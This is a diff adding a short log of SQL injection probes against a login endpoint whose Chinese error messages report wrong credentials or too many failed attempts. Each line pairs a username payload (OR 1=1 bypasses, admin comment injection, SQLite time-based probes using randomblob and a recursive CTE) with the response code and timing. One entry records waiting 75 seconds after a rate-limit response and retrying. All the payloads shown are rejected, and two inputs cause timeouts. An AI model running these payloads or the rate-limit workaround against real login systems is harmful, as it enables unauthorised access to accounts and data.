@@ -1,0 +1,13 @@
+base         u='zztest1' -> {"error":"账号或密码错误"}  | 401 TIME:0.239933
+or_true      u="' OR '1'='1' -- " -> {"error":"账号或密码错误"}  | 401 TIME:0.243331
+admin_dash   u="admin'-- " -> {"error":"账号或密码错误"}  | 401 TIME:0.242123
+or_1_1       u="' OR 1=1-- " -> {"error":"账号或密码错误"}  | 401 TIME:0.240166
+sqlite_slow  u="' AND 1=randomblob(300000000) -- " -> {"error":"账号或密码错误"}  | 401 TIME:0.248240
+sqlite_cte   u="' AND (WITH RECURSIVE c(x) AS (SELECT 1 UNION ALL SELECT x+1 FROM c WHERE x<3000000) SELECT count(*) FROM c)>0 -- " -> {"error":"登录失败次数过多，请稍后再试"}  | 429 TIME:0.195410
+HIT429 -> sleep 75 and retry once
+sqlite_cte   RETRY -> {"error":"账号或密码错误"}  | 401 TIME:0.233743
+admin_true   u="admin' OR '1'='1' -- " -> {"error":"账号或密码错误"}  | 401 TIME:0.240651
+quote_only   u="'" -> {"error":"账号或密码错误"}  | 401 TIME:0.240643
+dq_only      u='"' ->  | 000 TIME:30.002845
+backslash    u='\\' ->  | 000 TIME:30.002156
+DONE
